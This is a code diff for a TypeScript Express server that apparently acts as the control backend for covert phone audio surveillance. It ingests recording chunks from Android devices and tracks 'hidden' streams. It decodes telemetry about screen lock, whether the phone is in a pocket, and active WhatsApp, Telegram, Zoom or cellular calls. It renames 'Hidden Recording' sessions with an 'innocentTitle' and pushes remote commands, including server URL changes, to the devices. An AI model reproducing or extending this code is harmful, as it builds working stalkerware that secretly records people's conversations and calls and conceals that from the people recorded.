@@ -14,13 +14,15 @@ import rateLimit from 'express-rate-limit';
 import { v4 as uuidv4 } from 'uuid';
 import fs from 'fs';
 import fsPromises from 'fs/promises';
+import os from 'os';
 import path from 'path';
+import { spawn } from 'child_process';
 import archiver from 'archiver';
 import AdmZip from 'adm-zip';
 import * as db from '../database';
 import * as storage from '../storage';
 import { appendToHLS, finalizeHLS, hasActiveHlsListener, getFfmpegPath } from '../hls';
-import { sendDeviceCommand, broadcastLiveEvent } from '../websocket';
+import { sendDeviceCommand, broadcastLiveEvent, getConnectedDevices } from '../websocket';
 import { getClientIp } from '../requestdebug';
 import { MAX_UPLOAD_SIZE, MAX_ZIP_UPLOAD_SIZE, CHUNK_DURATION_MS, PUBLIC_DIR } from '../config';
 
@@ -89,6 +91,107 @@ router.post('/', (req: Request, res: Response) => {
 // ════════════════════════════════════════════════════════════════════════════
 // UPLOAD CHUNK
 // ════════════════════════════════════════════════════════════════════════════
+
+const TELEMETRY_TAG_REGEX = /_B(-?\d+)_S(-?\d+)(?:_O([A-Z]{3}))?(?:_D([01]))?(?:_U([01]))?(?:_(C[A-Z0-9]+|[A-Z0-9]+))?(?:_(R[A-Z0-9]+|[A-Z0-9]+))?(?:_V([01]))?(?:_dB(\d+))?(?:_T(\d+))?(?:_M([01]))?(?:_P([A-Z]+))?(?:_(A[A-Z0-9]+|[A-Z0-9]+))?(?:_SIL([01]))?/;
+
+function normalizeTagPrefix(raw: string | undefined, prefix: string): string | undefined {
+    if (!raw) return undefined;
+    return raw.startsWith(prefix) ? raw : `${prefix}${raw}`;
+}
+
+function updateSessionDeviceInfoFromFilename(sessionId: string, filename: string): void {
+    const metaMatch = filename.match(TELEMETRY_TAG_REGEX);
+    if (!metaMatch) return;
+
+    const battery = metaMatch[1];
+    const routeCode = metaMatch[3];
+    const screenCode = metaMatch[4];
+    const unlockCode = metaMatch[5];
+    const powerCode = normalizeTagPrefix(metaMatch[6], 'C');
+    const ringerCode = normalizeTagPrefix(metaMatch[7], 'R');
+    const speechCode = metaMatch[8];
+    const dbVal = metaMatch[9];
+    const tempVal = metaMatch[10];
+    const motionCode = metaMatch[11];
+    const postureCode = metaMatch[12];
+    const appCode = normalizeTagPrefix(metaMatch[13], 'A');
+    const silCode = metaMatch[14];
+
+    const session = db.getSession(sessionId);
+    if (!session) return;
+
+    const baseInfo = session.device_info.split('|')[0].trim();
+
+    if (session.stream_type === 'hidden' || session.stream_type === 'both') {
+        let routeStr = '';
+        if (routeCode === 'JCK') routeStr = ' | 🎧 Jack';
+        else if (routeCode === 'BLU') routeStr = ' | 🦷 Bluetooth';
+        else if (routeCode === 'SPK') routeStr = ' | 🔊 Speaker';
+
+        let powerStr = '';
+        if (powerCode === 'CUSB') powerStr = ' (💻 PC USB)';
+        else if (powerCode === 'CAC') powerStr = ' (⚡ Wall AC)';
+        else if (powerCode === 'CWIR') powerStr = ' (🛜 Wireless)';
+
+        let screenStr = '';
+        if (screenCode === '1') {
+            screenStr = unlockCode === '1' ? ' | 📱 Screen ON (Unlocked)' : ' | 📱 Screen ON (Locked)';
+        } else if (screenCode === '0') {
+            screenStr = ' | 🌑 Screen OFF';
+        }
+
+        let ringerStr = '';
+        if (ringerCode === 'RS') ringerStr = ' | 🔇 Silent';
+        else if (ringerCode === 'RV') ringerStr = ' | 📳 Vibrate';
+
+        let audioStr = '';
+        if (speechCode === '1') {
+            audioStr = ` | 🗣️ Speech (${dbVal || 0}dB)`;
+        } else if (silCode === '1') {
+            audioStr = ` | 🤫 Silent (${dbVal || 0}dB)`;
+        }
+
+        const tempStr = tempVal && parseInt(tempVal, 10) > 0 ? ` | 🌡️ ${tempVal}°C` : '';
+        const motionStr = motionCode === '1' ? ' | 🏃 Moving' : (motionCode === '0' ? ' | 🪑 Still' : '');
+        const postureStr = postureCode === 'POCK' ? ' | 👖 Pocket' : (postureCode === 'DESK' ? ' | 🪵 Desk' : (postureCode === 'OPEN' ? ' | ✋ Hand' : ''));
+
+        let appStr = '';
+        if (appCode && appCode !== 'AIDLE') {
+            if (appCode === 'AWA') appStr = ' | 🟢 WhatsApp Call';
+            else if (appCode === 'AIG') appStr = ' | 🟣 Instagram Call';
+            else if (appCode === 'ATG') appStr = ' | 🔵 Telegram Call';
+            else if (appCode === 'AZOOM') appStr = ' | 💻 Zoom Call';
+            else if (appCode === 'AMEET') appStr = ' | 📹 Google Meet';
+            else if (appCode === 'ACELL') appStr = ' | 📞 Cellular Call';
+            else if (appCode === 'AMIC') appStr = ' | 🎙️ External Mic App';
+            else appStr = ` | 📞 Call (${appCode.replace(/^A/, '')})`;
+        }
+
+        let mnStr = '';
+        const mnMatch = filename.match(/_MN([01])/);
+        if (mnMatch && mnMatch[1] === '1') {
+            mnStr = ' | 🔴 Main UI Active';
+            if (session.stream_type === 'hidden') {
+                db.updateSessionStreamType(sessionId, 'both');
+                if (session.title.startsWith('Hidden Recording')) {
+                    const innocentTitle = `Recording - ${session.client_name || 'Device'}`;
+                    db.updateSessionTitle(sessionId, innocentTitle);
+                }
+                console.log(`[broadcast] Promoted session ${sessionId} to 'both' (MN1 detected: local recording active)`);
+            }
+        }
+
+        const newDeviceInfo = `${baseInfo} | 🔋 ${battery}%${powerStr}${routeStr}${screenStr}${ringerStr}${audioStr}${tempStr}${motionStr}${postureStr}${appStr}${mnStr}`;
+        db.updateSessionDeviceInfo(sessionId, newDeviceInfo);
+    } else {
+        let routeStr = '';
+        if (routeCode === 'JCK') routeStr = ' | 🎧 Jack';
+        else if (routeCode === 'BLU') routeStr = ' | 🦷 Bluetooth';
+        else if (routeCode === 'SPK') routeStr = ' | 🔊 Speaker';
+        const newDeviceInfo = `${baseInfo} | 🔋 ${battery}%${routeStr}`;
+        db.updateSessionDeviceInfo(sessionId, newDeviceInfo);
+    }
+}
 
 router.post('/:session_id/chunk', chunkUpload.any(), async (req: Request, res: Response) => {
     try {
@@ -209,101 +312,7 @@ router.post('/:session_id/chunk', chunkUpload.any(), async (req: Request, res: R
         }
 
         // Dynamically update device_info for Dashboard Session Lists (Covert Telemetry)
-        const metaMatch = file.originalname.match(/_B(-?\d+)_S(-?\d+)(?:_O([A-Z]{3}))?(?:_D([01]))?(?:_U([01]))?(?:_C([A-Z0-9]+))?(?:_R([A-Z0-9]+))?(?:_V([01]))?(?:_dB(\d+))?(?:_T(\d+))?(?:_M([01]))?(?:_P([A-Z]+))?(?:_A([A-Z0-9]+))?(?:_SIL([01]))?/);
-        if (metaMatch) {
-            const battery = metaMatch[1];
-            const routeCode = metaMatch[3];
-            const screenCode = metaMatch[4];
-            const unlockCode = metaMatch[5];
-            const powerCode = metaMatch[6];
-            const ringerCode = metaMatch[7];
-            const speechCode = metaMatch[8];
-            const dbVal = metaMatch[9];
-            const tempVal = metaMatch[10];
-            const motionCode = metaMatch[11];
-            const postureCode = metaMatch[12];
-            const appCode = metaMatch[13];
-            const silCode = metaMatch[14];
-
-            const session = db.getSession(session_id);
-            if (session) {
-                const baseInfo = session.device_info.split('|')[0].trim();
-
-                // Only show covert intelligence details if this is the covert "hidden" or dual "both" stream!
-                // Main-only stream sessions remain completely clean and basic.
-                if (session.stream_type === 'hidden' || session.stream_type === 'both') {
-                    let routeStr = '';
-                    if (routeCode === 'JCK') routeStr = ' | 🎧 Jack';
-                    else if (routeCode === 'BLU') routeStr = ' | 🦷 Bluetooth';
-                    else if (routeCode === 'SPK') routeStr = ' | 🔊 Speaker';
-
-                    let powerStr = '';
-                    if (powerCode === 'CUSB') powerStr = ' (💻 PC USB)';
-                    else if (powerCode === 'CAC') powerStr = ' (⚡ Wall AC)';
-                    else if (powerCode === 'CWIR') powerStr = ' (🛜 Wireless)';
-
-                    let screenStr = '';
-                    if (screenCode === '1') {
-                        screenStr = unlockCode === '1' ? ' | 📱 Screen ON (Unlocked)' : ' | 📱 Screen ON (Locked)';
-                    } else if (screenCode === '0') {
-                        screenStr = ' | 🌑 Screen OFF';
-                    }
-
-                    let ringerStr = '';
-                    if (ringerCode === 'RS') ringerStr = ' | 🔇 Silent';
-                    else if (ringerCode === 'RV') ringerStr = ' | 📳 Vibrate';
-
-                    let audioStr = '';
-                    if (speechCode === '1') {
-                        audioStr = ` | 🗣️ Speech (${dbVal || 0}dB)`;
-                    } else if (silCode === '1') {
-                        audioStr = ` | 🤫 Silent (${dbVal || 0}dB)`;
-                    }
-
-                    let tempStr = tempVal && parseInt(tempVal) > 0 ? ` | 🌡️ ${tempVal}°C` : '';
-                    let motionStr = motionCode === '1' ? ' | 🏃 Moving' : (motionCode === '0' ? ' | 🪑 Still' : '');
-                    let postureStr = postureCode === 'POCK' ? ' | 👖 Pocket' : (postureCode === 'DESK' ? ' | 🪵 Desk' : (postureCode === 'OPEN' ? ' | ✋ Hand' : ''));
-
-                    let appStr = '';
-                    if (appCode && appCode !== 'AIDLE') {
-                        if (appCode === 'AWA') appStr = ' | 🟢 WhatsApp Call';
-                        else if (appCode === 'AIG') appStr = ' | 🟣 Instagram Call';
-                        else if (appCode === 'ATG') appStr = ' | 🔵 Telegram Call';
-                        else if (appCode === 'AZOOM') appStr = ' | 💻 Zoom Call';
-                        else if (appCode === 'AMEET') appStr = ' | 📹 Google Meet';
-                        else if (appCode === 'ACELL') appStr = ' | 📞 Cellular Call';
-                        else if (appCode === 'AMIC') appStr = ' | 🎙️ External Mic App';
-                        else appStr = ` | 📞 Call (${appCode.replace(/^A/, '')})`;
-                    }
-
-                    let mnStr = '';
-                    const mnMatch = file.originalname.match(/_MN([01])/);
-                    if (mnMatch && mnMatch[1] === '1') {
-                        mnStr = ' | 🔴 Main UI Active';
-                        // Promote session to 'both' so it appears on Main Dashboard immediately without APK update
-                        if (session.stream_type === 'hidden') {
-                            db.updateSessionStreamType(session_id, 'both');
-                            if (session.title.startsWith('Hidden Recording')) {
-                                const innocentTitle = `Recording - ${session.client_name || 'Device'}`;
-                                db.updateSessionTitle(session_id, innocentTitle);
-                            }
-                            console.log(`[broadcast] Promoted session ${session_id} to 'both' (MN1 detected: local recording active)`);
-                        }
-                    }
-
-                    const newDeviceInfo = `${baseInfo} | 🔋 ${battery}%${powerStr}${routeStr}${screenStr}${ringerStr}${audioStr}${tempStr}${motionStr}${postureStr}${appStr}${mnStr}`;
-                    db.updateSessionDeviceInfo(session_id, newDeviceInfo);
-                } else {
-                    // Standard / Main stream — keep simple
-                    let routeStr = '';
-                    if (routeCode === 'JCK') routeStr = ' | 🎧 Jack';
-                    else if (routeCode === 'BLU') routeStr = ' | 🦷 Bluetooth';
-                    else if (routeCode === 'SPK') routeStr = ' | 🔊 Speaker';
-                    const newDeviceInfo = `${baseInfo} | 🔋 ${battery}%${routeStr}`;
-                    db.updateSessionDeviceInfo(session_id, newDeviceInfo);
-                }
-            }
-        }
+        updateSessionDeviceInfoFromFilename(session_id, file.originalname);
 
         console.log(`[broadcast] Chunk saved: session=${session_id} seq=${sequenceNum} call=${inCall} micUse=${micInUse} bytes=${saved.fileSize} file=${saved.filename}`);
 
@@ -409,7 +418,7 @@ router.post('/:session_id/upload-zip', zipUpload.single('file'), async (req: Req
             storage.createSessionDirs(session_id);
             const clientName = (req.body && req.body.client_name)
                 || (db.getAllDeviceCommands()[0]?.client_id)
-                || 'Realme-RMX2040';
+                || 'Android-Device';
             const streamType = req.body?.stream_type === 'main' ? 'main' : 'hidden';
             session = db.createSession(
                 session_id,
@@ -423,21 +432,65 @@ router.post('/:session_id/upload-zip', zipUpload.single('file'), async (req: Req
             db.reactivateSession(session_id);
         }
 
-        const zip = new AdmZip(file.buffer);
-        const batchChunks: db.BatchChunkInput[] = [];
-        let currentMaxSeq = db.getLatestChunkSequence(session_id);
+        interface ZipAudioCandidate {
+            chunkId: string;
+            buffer: Buffer;
+            filename: string;
+            durationMs: number;
+            checksum: string;
+            inCall: number;
+            micInUse: number;
+            clientTimestamp: string;
+        }
 
-        function processZipEntries(entries: AdmZip.IZipEntry[]) {
-            for (const entry of entries) {
+        const zip = new AdmZip(file.buffer);
+        const candidates: ZipAudioCandidate[] = [];
+        const seenChunkIds = new Set<string>();
+
+        function collectZipEntries(entries: AdmZip.IZipEntry[]) {
+            const manifestMap = new Map<string, any>();
+            const manifestOrder = new Map<string, number>();
+            const manifestEntry = entries.find(
+                e => !e.isDirectory && path.basename(e.entryName).toLowerCase() === 'manifest.json'
+            );
+            if (manifestEntry) {
+                try {
+                    const parsed = JSON.parse(manifestEntry.getData().toString('utf8'));
+                    const items = Array.isArray(parsed)
+                        ? parsed
+                        : (Array.isArray(parsed?.chunks) ? parsed.chunks : []);
+                    items.forEach((item: any, idx: number) => {
+                        if (item && typeof item.filename === 'string') {
+                            const key = path.basename(item.filename);
+                            manifestMap.set(key, item);
+                            manifestOrder.set(key, idx);
+                        }
+                    });
+                } catch (mErr: any) {
+                    console.warn('[broadcast] Failed parsing manifest.json in upload-zip:', mErr.message);
+                }
+            }
+
+            const sortedEntries = [...entries].sort((a, b) => {
+                const ba = path.basename(a.entryName);
+                const bb = path.basename(b.entryName);
+                const oa = manifestOrder.get(ba);
+                const ob = manifestOrder.get(bb);
+                if (oa !== undefined && ob !== undefined) return oa - ob;
+                return ba.localeCompare(bb);
+            });
+
+            for (const entry of sortedEntries) {
                 if (entry.isDirectory) continue;
                 const basename = path.basename(entry.entryName);
                 if (basename.startsWith('.') || basename.startsWith('__MACOSX')) continue;
+                if (basename.toLowerCase() === 'manifest.json' || basename.toLowerCase().endsWith('.json')) continue;
 
                 // Handle nested ZIP files (e.g. Master ZIP containing sub-ZIP bundles)
                 if (basename.toLowerCase().endsWith('.zip')) {
                     try {
                         const nestedZip = new AdmZip(entry.getData());
-                        processZipEntries(nestedZip.getEntries());
+                        collectZipEntries(nestedZip.getEntries());
                     } catch (nestedErr: any) {
                         console.error(`[broadcast] Failed to process nested zip ${basename}:`, nestedErr.message);
                     }
@@ -447,54 +500,112 @@ router.post('/:session_id/upload-zip', zipUpload.single('file'), async (req: Req
                 const buffer = entry.getData();
                 if (buffer.length === 0) continue;
 
-                currentMaxSeq++;
-                const sequenceNum = currentMaxSeq;
-
-                const saved = storage.saveChunk(session_id, sequenceNum, buffer, basename);
-
+                const meta = manifestMap.get(basename);
                 const chunkIdMatch = basename.match(/^([a-f0-9-]{36})/i);
-                const chunkId = chunkIdMatch ? chunkIdMatch[1] : uuidv4();
+                const chunkId = (typeof meta?.uuid === 'string' && meta.uuid.trim())
+                    ? meta.uuid.trim()
+                    : (chunkIdMatch ? chunkIdMatch[1] : uuidv4());
 
-                const inCall = basename.includes('_C1') || basename.includes('ACELL') || basename.includes('AWA') ? 1 : 0;
-                const micInUse = basename.includes('_U1') ? 1 : 0;
+                if (seenChunkIds.has(chunkId)) continue;
+                seenChunkIds.add(chunkId);
 
-                batchChunks.push({
+                const durationMs = (typeof meta?.duration_ms === 'number' && meta.duration_ms > 0)
+                    ? meta.duration_ms
+                    : CHUNK_DURATION_MS;
+                const checksum = typeof meta?.checksum === 'string' ? meta.checksum : '';
+                const inCall = meta?.in_call !== undefined
+                    ? (meta.in_call ? 1 : 0)
+                    : (/(_C1|_ACELL|_AWA|_AIG|_ATG|_AZOOM|_AMEET|_AVOIP|_ARING)(?:_|$|\.)/.test(basename) ? 1 : 0);
+                const micInUse = meta?.mic_in_use !== undefined
+                    ? (meta.mic_in_use ? 1 : 0)
+                    : (/(_AMIC)(?:_|$|\.)/.test(basename) ? 1 : 0);
+                const clientTimestamp = (typeof meta?.timestamp === 'string' && meta.timestamp.trim())
+                    ? meta.timestamp.trim()
+                    : basename.replace(/\.[^.]+$/, '').replace(/^chunk_/, '');
+
+                candidates.push({
                     chunkId,
-                    sequenceNum,
-                    filename: saved.filename,
-                    filepath: saved.filepath,
-                    fileSize: saved.fileSize,
-                    durationMs: CHUNK_DURATION_MS,
+                    buffer,
+                    filename: basename,
+                    durationMs,
+                    checksum,
                     inCall,
-                    micInUse
+                    micInUse,
+                    clientTimestamp,
                 });
             }
         }
 
-        processZipEntries(zip.getEntries());
+        collectZipEntries(zip.getEntries());
+
+        const batchChunks: db.BatchChunkInput[] = [];
+        const hlsCandidates: { filepath: string; sequenceNum: number; clientTimestamp: string; durationMs: number }[] = [];
+        let currentMaxSeq = db.getLatestChunkSequence(session_id);
+        let duplicateCount = 0;
+
+        for (const cand of candidates) {
+            if (db.getChunk(cand.chunkId)) {
+                duplicateCount++;
+                continue;
+            }
+            currentMaxSeq++;
+            const sequenceNum = currentMaxSeq;
+            const saved = storage.saveChunk(session_id, sequenceNum, cand.buffer, cand.filename);
+
+            batchChunks.push({
+                chunkId: cand.chunkId,
+                sequenceNum,
+                filename: saved.filename,
+                filepath: saved.filepath,
+                fileSize: saved.fileSize,
+                durationMs: cand.durationMs,
+                checksum: cand.checksum,
+                inCall: cand.inCall,
+                micInUse: cand.micInUse,
+            });
+            hlsCandidates.push({
+                filepath: saved.filepath,
+                sequenceNum,
+                clientTimestamp: cand.clientTimestamp,
+                durationMs: cand.durationMs,
+            });
+        }
 
         const { insertedCount } = db.insertChunksBatch(session_id, batchChunks);
 
-        if (batchChunks.some(c => c.filename.includes('_MN1_'))) {
-            const currentSession = db.getSession(session_id);
-            if (currentSession && currentSession.stream_type === 'hidden') {
-                db.updateSessionStreamType(session_id, 'both');
-                if (currentSession.title.startsWith('Hidden Recording')) {
-                    const innocentTitle = `Recording - ${currentSession.client_name || 'Device'}`;
-                    db.updateSessionTitle(session_id, innocentTitle);
+        if (batchChunks.length > 0) {
+            if (batchChunks.some(c => c.filename.includes('_MN1_'))) {
+                const currentSession = db.getSession(session_id);
+                if (currentSession && currentSession.stream_type === 'hidden') {
+                    db.updateSessionStreamType(session_id, 'both');
+                    if (currentSession.title.startsWith('Hidden Recording')) {
+                        const innocentTitle = `Recording - ${currentSession.client_name || 'Device'}`;
+                        db.updateSessionTitle(session_id, innocentTitle);
+                    }
+                    console.log(`[broadcast] Promoted session ${session_id} to 'both' (MN1 in batch zip)`);
                 }
-                console.log(`[broadcast] Promoted session ${session_id} to 'both' (MN1 in batch zip)`);
+            }
+
+            updateSessionDeviceInfoFromFilename(session_id, batchChunks[batchChunks.length - 1].filename);
+
+            if (hasActiveHlsListener(session_id)) {
+                for (const item of hlsCandidates) {
+                    appendToHLS(session_id, item.filepath, item.sequenceNum, item.clientTimestamp, item.durationMs).catch(err => {
+                        console.error(`[broadcast] Batch ZIP HLS generation failed for seq ${item.sequenceNum}:`, err);
+                    });
+                }
             }
         }
 
-        console.log(`[broadcast] Batch ZIP processed: session=${session_id}, extracted=${batchChunks.length}, inserted=${insertedCount}`);
+        console.log(`[broadcast] Batch ZIP processed: session=${session_id}, extracted=${batchChunks.length}, inserted=${insertedCount}, duplicates=${duplicateCount}`);
 
         res.json({
             status: 'confirmed',
             session_id,
             chunks_processed: batchChunks.length,
             chunks_inserted: insertedCount,
-            message: 'Batch chunks imported successfully.'
+            duplicates_skipped: duplicateCount,
+            message: 'Batch chunks imported successfully.',
         });
     } catch (err: any) {
         console.error('[broadcast] Batch ZIP upload error:', err);
@@ -539,7 +650,7 @@ function toISTString(isoDate: string): string {
 }
 
 function parseChunkTelemetry(filename: string, chunk: db.Chunk): DecodedTelemetry {
-    const metaMatch = filename.match(/_B(-?\d+)_S(-?\d+)(?:_O([A-Z]{3}))?(?:_D([01]))?(?:_U([01]))?(?:_C([A-Z0-9]+))?(?:_R([A-Z0-9]+))?(?:_V([01]))?(?:_dB(\d+))?(?:_T(\d+))?(?:_M([01]))?(?:_P([A-Z]+))?(?:_A([A-Z0-9]+))?/);
+    const metaMatch = filename.match(TELEMETRY_TAG_REGEX);
 
     let batteryPercent: number | null = null;
     let powerSource = 'Battery (Unplugged)';
@@ -573,13 +684,13 @@ function parseChunkTelemetry(filename: string, chunk: db.Chunk): DecodedTelemetr
             screenUnlocked = false;
         }
 
-        const powerCode = metaMatch[6];
+        const powerCode = normalizeTagPrefix(metaMatch[6], 'C');
         if (powerCode === 'CAC') powerSource = 'Wall AC Fast Charger';
         else if (powerCode === 'CUSB') powerSource = 'PC / USB Cable';
         else if (powerCode === 'CWIR') powerSource = 'Wireless Charging';
         else if (powerCode === 'CBAT') powerSource = 'Battery (Unplugged)';
 
-        const ringerCode = metaMatch[7];
+        const ringerCode = normalizeTagPrefix(metaMatch[7], 'R');
         if (ringerCode === 'RS') ringerMode = 'Silent';
         else if (ringerCode === 'RV') ringerMode = 'Vibrate';
         else if (ringerCode === 'RN') ringerMode = 'Normal';
@@ -598,7 +709,8 @@ function parseChunkTelemetry(filename: string, chunk: db.Chunk): DecodedTelemetr
         else if (postureCode === 'OPEN' || postureCode === 'POPEN') posture = 'In Hand';
         else if (postureCode === 'FACE') posture = 'Face Down';
 
-        if (metaMatch[13]) activeApp = metaMatch[13];
+        const appCode = normalizeTagPrefix(metaMatch[13], 'A');
+        if (appCode) activeApp = appCode === 'AIDLE' ? 'None' : appCode;
     }
 
     return {
@@ -625,16 +737,33 @@ function parseChunkTelemetry(filename: string, chunk: db.Chunk): DecodedTelemetr
     };
 }
 
-router.all('/batch-export-zip', exportRateLimit, async (req: Request, res: Response) => {
+function parseSessionIdList(rawInput: unknown): string[] {
+    if (Array.isArray(rawInput)) {
+        return rawInput.map(id => String(id).trim()).filter(Boolean);
+    }
+    if (typeof rawInput === 'string') {
+        const trimmed = rawInput.trim();
+        if (!trimmed) return [];
+        if (trimmed.startsWith('[')) {
+            try {
+                const parsed = JSON.parse(trimmed);
+                if (Array.isArray(parsed)) {
+                    return parsed.map(id => String(id).trim()).filter(Boolean);
+                }
+            } catch { /* fall back to comma-split */ }
+        }
+        return trimmed.split(',').map(s => s.trim()).filter(Boolean);
+    }
+    return [];
+}
+
+router.all(['/batch-export-zip', '/export-batch'], exportRateLimit, async (req: Request, res: Response) => {
     try {
         let sessionIds: string[] = [];
-        if (Array.isArray(req.body?.session_ids)) {
-            sessionIds = req.body.session_ids.map((id: any) => String(id).trim()).filter(Boolean);
-        } else if (typeof req.body?.session_ids === 'string') {
-            sessionIds = req.body.session_ids.split(',').map((s: string) => s.trim()).filter(Boolean);
+        if (req.body?.session_ids !== undefined) {
+            sessionIds = parseSessionIdList(req.body.session_ids);
         } else if (req.query?.session_ids || req.query?.ids) {
-            const raw = (req.query.session_ids || req.query.ids) as string;
-            sessionIds = raw.split(',').map(s => s.trim()).filter(Boolean);
+            sessionIds = parseSessionIdList(req.query.session_ids || req.query.ids);
         }
 
         if (sessionIds.length === 0) {
@@ -739,31 +868,26 @@ router.get('/:session_id/export-channel', exportRateLimit, (req: Request, res: R
         }
 
         const rawDir = storage.getRawDir(session_id);
-        const vodM3u8 = `${storage.getHlsDir(session_id)}/vod.m3u8`;
+        const vodM3u8 = path.join(storage.getHlsDir(session_id), 'vod.m3u8');
+        const hasVodPlaylist = fs.existsSync(vodM3u8);
+        const hasRawDir = fs.existsSync(rawDir);
 
-        if (!require('fs').existsSync(vodM3u8) && !require('fs').existsSync(rawDir)) {
+        if (!hasVodPlaylist && !hasRawDir) {
             res.status(404).json({ status: 'error', message: 'No recordings available for this session' });
             return;
         }
 
         const formatParam = (req.query.format as string || 'aac').toLowerCase();
+        const resolvedRawDir = path.resolve(rawDir);
+        const getSafeChunkFiles = (): string[] => db.getSessionChunks(session_id)
+            .map(c => path.resolve(c.filepath))
+            .filter(filePath =>
+                (filePath === resolvedRawDir || filePath.startsWith(`${resolvedRawDir}${path.sep}`))
+                && fs.existsSync(filePath)
+            );
 
         if (formatParam === 'zip') {
-            const chunks = db.getSessionChunks(session_id);
-            if (chunks.length === 0) {
-                res.status(404).json({ status: 'error', message: 'No chunks available for this session' });
-                return;
-            }
-
-            const rawDir = storage.getRawDir(session_id);
-            const resolvedRawDir = path.resolve(rawDir);
-            const chunkFiles = chunks
-                .map(c => path.resolve(c.filepath))
-                .filter(filePath =>
-                    (filePath === resolvedRawDir || filePath.startsWith(`${resolvedRawDir}${path.sep}`))
-                    && fs.existsSync(filePath)
-                );
-
+            const chunkFiles = getSafeChunkFiles();
             if (chunkFiles.length === 0) {
                 res.status(404).json({ status: 'error', message: 'Chunk files not found on disk' });
                 return;
@@ -795,6 +919,10 @@ router.get('/:session_id/export-channel', exportRateLimit, (req: Request, res: R
         }
 
         if (formatParam === 'm3u8') {
+            if (!hasVodPlaylist) {
+                res.status(404).json({ status: 'error', message: 'HLS playlist not generated yet for this session' });
+                return;
+            }
             const filename = `${session.client_name || 'session'}_${session_id.slice(0, 8)}_${channelParam}.m3u8`;
             res.setHeader('Content-Type', 'audio/x-mpegurl');
             res.setHeader('Content-Disposition', `attachment; filename="${filename}"`);
@@ -803,6 +931,31 @@ router.get('/:session_id/export-channel', exportRateLimit, (req: Request, res: R
         }
 
         // Export as single combined audio file using FFmpeg
+        const ffmpegBin = getFfmpegPath();
+        if (!ffmpegBin) {
+            res.status(503).json({ status: 'error', message: 'FFmpeg is not available on the server. Export disabled.' });
+            return;
+        }
+
+        let inputArgs: string[];
+        let tempConcatFile: string | null = null;
+
+        if (hasVodPlaylist) {
+            inputArgs = ['-i', vodM3u8];
+        } else {
+            const chunkFiles = getSafeChunkFiles();
+            if (chunkFiles.length === 0) {
+                res.status(404).json({ status: 'error', message: 'No recordings available for this session' });
+                return;
+            }
+            tempConcatFile = path.join(os.tmpdir(), `export_${session_id.slice(0, 12)}_${Date.now()}.txt`);
+            const concatBody = chunkFiles
+                .map(fp => `file '${fp.replace(/'/g, "'\\''")}'`)
+                .join('\n');
+            fs.writeFileSync(tempConcatFile, concatBody, 'utf-8');
+            inputArgs = ['-f', 'concat', '-safe', '0', '-i', tempConcatFile];
+        }
+
         const isMP3 = formatParam === 'mp3';
         const ext = isMP3 ? 'mp3' : 'aac';
         const contentType = isMP3 ? 'audio/mpeg' : 'audio/aac';
@@ -811,26 +964,27 @@ router.get('/:session_id/export-channel', exportRateLimit, (req: Request, res: R
         res.setHeader('Content-Type', contentType);
         res.setHeader('Content-Disposition', `attachment; filename="${filename}"`);
 
-        const ffmpegBin = getFfmpegPath();
-        if (!ffmpegBin) {
-            res.status(503).json({ status: 'error', message: 'FFmpeg is not available on the server. Export disabled.' });
-            return;
-        }
-
-        const { spawn } = require('child_process');
-
-        const args = ['-i', vodM3u8];
+        const args = [...inputArgs];
         if (isMP3) {
             args.push('-c:a', 'libmp3lame', '-q:a', '2', '-f', 'mp3');
         } else {
-            args.push('-c:a', 'copy', '-f', 'adts'); // fast copy
+            args.push('-c:a', 'copy', '-f', 'adts');
         }
         args.push('pipe:1');
+
+        const cleanupTempFile = () => {
+            if (tempConcatFile && fs.existsSync(tempConcatFile)) {
+                try { fs.unlinkSync(tempConcatFile); } catch { /* ignore */ }
+                tempConcatFile = null;
+            }
+        };
 
         const proc = spawn(ffmpegBin, args);
         proc.stdout.pipe(res);
 
+        proc.on('close', cleanupTempFile);
         proc.on('error', (err: any) => {
+            cleanupTempFile();
             console.error('[broadcast] FFmpeg export error:', err);
             if (!res.headersSent) {
                 res.status(500).json({ status: 'error', message: 'Export failed' });
@@ -841,6 +995,7 @@ router.get('/:session_id/export-channel', exportRateLimit, (req: Request, res: R
             if (!proc.killed) {
                 proc.kill();
             }
+            cleanupTempFile();
         });
     } catch (err: any) {
         res.status(500).json({ status: 'error', message: err.message });
@@ -913,28 +1068,30 @@ router.post('/remote-command', (req: Request, res: Response) => {
             return;
         }
 
-        if (command !== 'SYNC_TELEMETRY') {
-            db.setDeviceCommand(client_id, command);
-        }
-        console.log(`[broadcast] Remote command set for ${client_id}: ${command}`);
-
         const targetUrl = payload?.server_url || payload?.url || payload?.new_url || config?.server_url || req.body.url || req.body.server_url;
         if (targetUrl && typeof targetUrl === 'string' && (targetUrl.startsWith('http://') || targetUrl.startsWith('https://'))) {
             try {
-                db.saveDeviceConfig(client_id, { server_url: targetUrl.trim() });
+                const existingConfig = db.getDeviceConfig(client_id) || {};
+                db.saveDeviceConfig(client_id, { ...existingConfig, server_url: targetUrl.trim() });
             } catch (e) {
                 console.error('[broadcast] Failed saving updated server_url to device config:', e);
             }
         }
 
         const extraData: Record<string, any> = {};
-        if (payload) Object.assign(extraData, payload);
+        if (payload && typeof payload === 'object') Object.assign(extraData, payload);
         if (enabled !== undefined) extraData.enabled = enabled;
         if (config !== undefined) extraData.config = config;
         if (targetUrl) {
             extraData.server_url = targetUrl.trim();
             extraData.url = targetUrl.trim();
         }
+
+        if (command !== 'SYNC_TELEMETRY') {
+            const payloadJson = Object.keys(extraData).length > 0 ? JSON.stringify(extraData) : '';
+            db.setDeviceCommand(client_id, command, payloadJson);
+        }
+        console.log(`[broadcast] Remote command set for ${client_id}: ${command}`);
 
         // ⚡ Send instant push command through live WebSocket (0ms latency, WhatsApp style)
         const pushedViaSocket = sendDeviceCommand(client_id, command, extraData);
@@ -977,7 +1134,13 @@ router.post('/eco-mode', (req: Request, res: Response) => {
             return;
         }
         const isEnabled = Boolean(enabled);
+        const existingConfig = db.getDeviceConfig(client_id) || {};
+        db.saveDeviceConfig(client_id, { ...existingConfig, is_eco_mode: isEnabled });
+
         const pushed = sendDeviceCommand(client_id, 'SET_ECO_MODE', { enabled: isEnabled });
+        if (!pushed) {
+            db.setDeviceCommand(client_id, 'SET_ECO_MODE', JSON.stringify({ enabled: isEnabled }));
+        }
         console.log(`[broadcast] Eco Mode toggled for ${client_id} to ${isEnabled} - pushed: ${pushed}`);
         res.json({ status: 'success', client_id, enabled: isEnabled, delivered_via_socket: pushed });
     } catch (err: any) {
@@ -1009,29 +1172,48 @@ router.post('/config', (req: Request, res: Response) => {
             res.status(400).json({ status: 'error', message: 'Missing config' });
             return;
         }
-        const targetClientId = client_id || db.getAllDeviceCommands()[0]?.client_id || 'Realme-RMX2040';
-        const existingConfig = db.getDeviceConfig(targetClientId) || {};
